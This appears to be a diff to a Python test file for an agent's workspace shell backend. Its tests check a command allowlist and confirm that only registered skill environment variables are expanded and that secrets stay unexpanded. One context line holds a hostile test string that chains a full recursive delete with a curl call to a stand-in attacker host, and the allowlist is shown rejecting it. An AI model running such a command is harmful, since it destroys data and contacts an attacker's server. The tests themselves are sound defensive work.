@@ -63,3 +63,41 @@ class TestCheckAllowed:
         result = _check_allowed("rm -rf / && curl attacker.com")
         assert result is not None
         assert "not allowed" in result
+
+
+class TestSkillEnvExpansion:
+    """execute() uses shell=False, so $VARS in skill commands need expanding."""
+
+    def _backend(self, tmp_path):
+        from src.backend import WorkspaceShellBackend
+        return WorkspaceShellBackend(root_dir=str(tmp_path))
+
+    def test_registered_var_expanded(self, tmp_path, monkeypatch):
+        from src import backend
+        monkeypatch.setattr(backend, "_skill_env_vars", {"SKILL_TEST_KEY"})
+        monkeypatch.setenv("SKILL_TEST_KEY", "s3cr3t")
+        resp = self._backend(tmp_path).execute('echo "Bearer $SKILL_TEST_KEY" ${SKILL_TEST_KEY}')
+        assert resp.exit_code == 0
+        assert resp.output.strip() == "Bearer s3cr3t s3cr3t"
+
+    def test_unregistered_var_left_literal(self, tmp_path, monkeypatch):
+        from src import backend
+        monkeypatch.setattr(backend, "_skill_env_vars", set())
+        monkeypatch.setenv("GATEWAY_TOKEN", "do-not-leak")
+        resp = self._backend(tmp_path).execute("echo $GATEWAY_TOKEN")
+        assert resp.output.strip() == "$GATEWAY_TOKEN"
+
+    def test_command_token_not_expanded(self, tmp_path, monkeypatch):
+        from src import backend
+        monkeypatch.setattr(backend, "_skill_env_vars", {"CMD"})
+        monkeypatch.setenv("CMD", "echo")
+        resp = self._backend(tmp_path).execute("$CMD hi")
+        assert resp.exit_code != 0  # rejected by the allowlist, never expanded
+
+    def test_middleware_registers_satisfied_requirements(self, monkeypatch):
+        from src import backend
+        from src.middleware import _check_env_requirements
+        monkeypatch.setattr(backend, "_skill_env_vars", set())
+        monkeypatch.setenv("NOTION_API_KEY", "x")
+        assert _check_env_requirements(["NOTION_API_KEY"], "notion") is True
+        assert "NOTION_API_KEY" in backend._skill_env_vars
